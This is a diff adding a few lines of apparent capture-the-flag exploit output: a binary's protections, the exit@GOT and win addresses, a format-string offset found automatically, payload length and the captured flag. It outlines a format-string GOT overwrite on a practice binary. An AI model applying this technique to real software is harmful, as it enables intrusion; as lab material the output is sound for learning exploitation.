@@ -1,0 +1,7 @@
+    protections: arch=amd64 RELRO=Partial canary=True NX=True PIE=False
+    exit@GOT: 0x404040
+    win: 0x4013b4
+[*] FmtStr sends test strings until it finds which %N$p points at our own buffer
+    offset: 6
+    payload length: 40
+[+] FLAG: FLAG{exit_now_means_win}
